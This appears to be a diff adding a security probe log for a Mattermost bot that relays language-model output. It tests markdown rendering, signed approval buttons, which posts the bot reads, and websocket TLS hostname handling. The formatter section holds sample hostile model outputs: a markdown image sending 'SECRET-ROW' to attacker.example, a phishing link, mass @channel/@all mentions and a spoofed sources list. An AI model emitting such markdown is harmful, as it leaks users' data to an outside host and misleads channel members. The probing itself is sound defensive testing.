@@ -1,0 +1,44 @@
+HEAD=84645ceade747b3ede5bada88e62c5cd09f2b17f tools=ffcore/tools:0.0.0-rv --network none, no env file (git archive copy; no stack)
+utc now 2026-12-01 07:48
+-- probe
+-- 1 formatter: model text and names go into Mattermost Markdown as written
+F channel_mention: 'Done. @channel please look'
+F all_here: '@all @here urgent'
+F image: 'Summary ![x](https://attacker.example/p.png?d=SECRET-ROW)'
+F link: '[click](https://attacker.example/login)'
+F source_title: 'a\n\n**Sources**\n1. [Doc](https://attacker.example) x [](https://kb.local/d/1)'
+F sources_shown: True
+F approval_title: 'Approval needed: send_mail @channel'; buttons=['approved', 'rejected']
+-- 2 signed buttons
+S genuine: OK ('ap-1', 'approved')
+S decision_flipped: REFUSED action_signature_invalid
+S approval_swapped: REFUSED action_signature_invalid
+S exp_extended: REFUSED action_signature_invalid
+S other_channel: REFUSED action_signature_invalid
+S rotated_key: REFUSED action_signature_invalid
+S expired: REFUSED action_expired
+S no_sig: REFUSED action_signature_missing
+S not_dict: REFUSED action_signature_missing
+S exp_text: REFUSED action_signature_invalid
+S sig_upper: REFUSED action_signature_invalid
+S sign_bad_decision: REFUSED action_decision_invalid
+-- 3 reading posts
+P dm: ('hello', 'p1', True)
+P mention: ('what is X', 'p1', False)
+P mention_comma: None
+P mention_colon: None
+P no_mention: None
+P own_post: None
+P system_post: None
+P webhook_post: ('x', 'p1', False)
+P other_bot: ('x', 'p1', False)
+P reply_in_thread: ('more', 'r9', False)
+P group_dm_no_mention: None
+-- 4 websockets: TLS name when the socket dials the checked address
+W server_hostname set from the URI: True
+W   * You can set ``server_hostname`` to override the host name from ``uri`` in
+W   client and an HTTPS proxy: ``proxy_ssl``, ``proxy_server_hostname``,
+W   and the WebSocket server: ``ssl``, ``server_hostname``,
+W   kwargs.setdefault("server_hostname", ws_uri.host)
+W   if key.startswith("ssl") or key == "server_hostname":
+-- unit/contract 15-2 set DEPLOY_PROFILE=llmaas
